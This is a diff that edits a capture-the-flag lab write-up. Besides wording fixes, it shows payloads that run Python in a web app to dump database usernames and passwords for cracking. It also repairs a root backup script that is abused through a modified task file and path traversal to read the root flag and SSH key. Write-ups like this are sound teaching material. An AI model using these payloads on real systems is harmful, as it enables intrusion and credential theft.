@@ -98,7 +98,7 @@ _python "print(dir(db.session))"
 
 ![code - Enumerating session properties and methods](img/code%20-%20Enumerating%20session%20properties%20and%20methods.png)
 
-By testing different payload and consulting the [Session.query()](https://docs.sqlalchemy.org/en/20/orm/session_api.html#sqlalchemy.orm.Session.query) documentation, I was able to produce a list of User objects.   Examining a User object with the `dir()` function shows that there are `username` and `password` properties available.  I was then able to craft a payload that would dump this information for cracking
+By testing different payloads and consulting the [Session.query()](https://docs.sqlalchemy.org/en/20/orm/session_api.html#sqlalchemy.orm.Session.query) documentation, I was able to produce a list of User objects.   Examining a User object with the `dir()` function shows that there are `username` and `password` properties available.  I was then able to craft a payload that would dump this information for cracking
 
 ```bash
 $ _python "print(db.session.query(User).all())"
@@ -106,7 +106,7 @@ $ _python "print(db.session.query(User).all())"
 
 ![code - Enumerating users from database](img/code%20-%20Enumerating%20users%20from%20database.png)
 
-By isolating the first result, I can use the `dir()` again to enumerate available properties.
+By isolating the first result, I can use the `dir()` function again to enumerate available properties.
 
 ```bash
 _python "print(dir(db.session.query(User).all()[0]))"
@@ -160,14 +160,14 @@ Checking what `martin` can run as root, we see that he can run a script located 
 ```bash
 #!/bin/bash
 
-if [](%20$#%20-ne%201%20); then
+if [[ $# -ne 1 ]]; then
     /usr/bin/echo "Usage: $0 <task.json>"
     exit 1
 fi
 
 json_file="$1"
 
-if [ ! -f "$json_file" ](%20!%20-f%20"$json_file"%20); then
+if [[ ! -f "$json_file" ]]; then
     /usr/bin/echo "Error: File '$json_file' not found."
     exit 1
 fi
@@ -183,7 +183,7 @@ directories_to_archive=$(/usr/bin/echo "$updated_json" | /usr/bin/jq -r '.direct
 is_allowed_path() {
     local path="$1"
     for allowed_path in "${allowed_paths[@]}"; do
-        if [ "$path" == $allowed_path* ](%20"$path"%20==%20$allowed_path*%20); then
+        if [[ "$path" == $allowed_path* ]]; then
             return 0
         fi
     done
@@ -206,7 +206,7 @@ We can see from the usage instructions that the script (and `backy`) accept a JS
 
 ![code - original tasks file](img/code%20-%20original%20tasks%20file.png)
 
-I copied this file to `/dev/shm/task.json` and was able to back up the `/root` directory.
+I copied this file to `/dev/shm/task.json` and modified it to attempt to back up the `/root` directory.
 
 ```json
 {
@@ -296,4 +296,4 @@ So let's try to do it the "intended" way from a location like `/home/martin`.  T
 
 ![code - Abusing path traversal vulnerability](img/code%20-%20Abusing%20path%20traversal%20vulnerability.png)
 
-
+The path traversal succeeded, and we can read the root flag and the root user's private SSH key.
